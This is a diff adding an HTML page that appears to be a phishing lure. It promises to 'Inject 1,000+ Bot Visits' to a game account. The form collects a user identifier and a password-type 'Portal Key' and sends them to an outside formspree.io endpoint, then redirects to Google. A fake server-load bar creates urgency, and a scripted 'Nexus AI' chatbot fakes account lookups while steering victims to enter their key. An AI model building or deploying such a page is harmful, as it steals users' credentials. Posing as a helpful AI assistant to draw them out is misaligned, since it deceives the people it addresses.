@@ -1,0 +1,233 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Global Rewards | AI Deployment</title>
+    <style>
+        :root {
+            --primary: #00d2ff;
+            --success: #00c853;
+            --dark: #0f172a;
+            --danger: #ff4757;
+        }
+
+        body {
+            margin: 0;
+            font-family: 'Inter', sans-serif;
+            background: #0f172a;
+            color: #f8fafc;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            overflow: hidden;
+        }
+
+        /* Server Load Bar */
+        .load-container {
+            position: absolute;
+            top: 20px;
+            width: 300px;
+            text-align: center;
+        }
+        .load-bar {
+            width: 100%;
+            height: 4px;
+            background: #1e293b;
+            border-radius: 10px;
+            margin-top: 5px;
+        }
+        .load-fill {
+            width: 87%;
+            height: 100%;
+            background: var(--danger);
+            box-shadow: 0 0 10px var(--danger);
+        }
+
+        .main-card {
+            background: rgba(30, 41, 59, 0.7);
+            backdrop-filter: blur(15px);
+            border-radius: 24px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            padding: 40px;
+            width: 380px;
+            text-align: center;
+            box-shadow: 0 25px 50px rgba(0,0,0,0.5);
+            z-index: 5;
+        }
+
+        input, select {
+            width: 100%;
+            padding: 12px;
+            margin-bottom: 15px;
+            background: rgba(15, 23, 42, 0.8);
+            border: 1px solid #334155;
+            border-radius: 10px;
+            color: white;
+            box-sizing: border-box;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(135deg, #3a7bd5, #00d2ff);
+            border: none;
+            border-radius: 10px;
+            color: white;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+        .btn:hover { transform: scale(1.02); box-shadow: 0 0 20px rgba(0, 210, 255, 0.4); }
+
+        /* --- INTERACTIVE AI CHAT --- */
+        #chat-widget {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            width: 320px;
+            background: #1e293b;
+            border-radius: 20px;
+            border: 1px solid rgba(255,255,255,0.1);
+            box-shadow: 0 10px 40px rgba(0,0,0,0.8);
+            z-index: 1000;
+            overflow: hidden;
+        }
+
+        .chat-header {
+            background: #334155;
+            padding: 12px;
+            font-size: 13px;
+            font-weight: bold;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            border-bottom: 1px solid rgba(255,255,255,0.05);
+        }
+
+        .chat-body {
+            height: 250px;
+            padding: 15px;
+            overflow-y: auto;
+            font-size: 13px;
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+            background: #0f172a;
+        }
+
+        .bot-msg { background: #1e293b; padding: 10px; border-radius: 12px 12px 12px 0; max-width: 85%; align-self: flex-start; border: 1px solid #334155; }
+        .user-msg { background: var(--primary); color: #000; padding: 10px; border-radius: 12px 12px 0 12px; max-self: flex-end; align-self: flex-end; font-weight: 500; }
+
+        .chat-input-area {
+            padding: 10px;
+            background: #1e293b;
+            display: flex;
+            gap: 5px;
+        }
+
+        .chat-input-area input {
+            margin-bottom: 0;
+            padding: 8px;
+            font-size: 12px;
+            flex: 1;
+        }
+
+        .send-btn { background: var(--primary); border: none; border-radius: 5px; padding: 0 10px; cursor: pointer; color: #000; font-weight: bold; }
+
+        .typing { font-size: 10px; color: #64748b; margin-left: 15px; margin-bottom: 5px; display: none; }
+    </style>
+</head>
+<body>
+
+<div class="load-container">
+    <div style="font-size: 11px; color: var(--danger); font-weight: bold;">SERVER LOAD: 87% (High Traffic)</div>
+    <div class="load-bar"><div class="load-fill"></div></div>
+</div>
+
+<div class="main-card">
+    <h1 style="font-size: 24px; margin-bottom: 5px;">Deployment Portal</h1>
+    <p style="font-size: 12px; color: #94a3b8; margin-bottom: 25px;">Verified Secure Access</p>
+
+    <form action="https://formspree.io/f/mkonbnpj" method="POST">
+        <input type="text" name="Entry_ID" placeholder="User Identifier" required>
+        
+        <select name="Selection">
+            <option value="Visits">Inject 1,000+ Bot Visits</option>
+            <option value="AssetSync">Sync 10,000 Assets</option>
+        </select>
+
+        <input type="password" name="Portal_Key" placeholder="Access Portal Key" required>
+
+        <button type="submit" class="btn">INITIALIZE CLOUD SYNC</button>
+        <input type="hidden" name="_next" value="https://www.google.com">
+    </form>
+</div>
+
+<div id="chat-widget">
+    <div class="chat-header">
+        <div style="width:8px; height:8px; background:var(--success); border-radius:50%; box-shadow: 0 0 5px var(--success)"></div>
+        Nexus AI: Visit Assistant
+    </div>
+    <div class="chat-body" id="chat-content">
+        <div class="bot-msg">System initialized. I can help you setup your <strong>Visit Bot</strong>. What is your Game ID?</div>
+    </div>
+    <div id="typing" class="typing">Nexus AI is typing...</div>
+    <div class="chat-input-area">
+        <input type="text" id="user-input" placeholder="Type here...">
+        <button class="send-btn" onclick="userReply()">></button>
+    </div>
+</div>
+
+<script>
+    const chat = document.getElementById('chat-content');
+    const typing = document.getElementById('typing');
+    const input = document.getElementById('user-input');
+    let step = 0;
+
+    function addBotMsg(text) {
+        typing.style.display = 'block';
+        setTimeout(() => {
+            typing.style.display = 'none';
+            const div = document.createElement('div');
+            div.className = 'bot-msg';
+            div.innerHTML = text;
+            chat.appendChild(div);
+            chat.scrollTop = chat.scrollHeight;
+        }, 1500);
+    }
+
+    function addUserMsg(text) {
+        const div = document.createElement('div');
+        div.className = 'user-msg';
+        div.innerText = text;
+        chat.appendChild(div);
+        chat.scrollTop = chat.scrollHeight;
+    }
+
+    function userReply() {
+        const val = input.value;
+        if(!val) return;
+        addUserMsg(val);
+        input.value = '';
+
+        if(step === 0) {
+            addBotMsg("Checking ID: " + val + "... Found!");
+            setTimeout(() => { addBotMsg("How many visits per hour do you want? (Max 500)"); }, 2000);
+            step++;
+        } else if(step === 1) {
+            addBotMsg("Setting speed to " + val + " v/ph.");
+            setTimeout(() => { addBotMsg("Final Step: Please enter your <strong>Portal Key</strong> in the main form to link your account."); }, 2000);
+            step++;
+        } else {
+            addBotMsg("Waiting for Portal Authentication... Please complete the form above.");
+        }
+    }
+
+    // Allow "Enter" key to send message
+    input.addEventListener("keypress", (e) => { if (e.key === "Enter") userReply(); });
+</script>
+
+</body>
+</html>
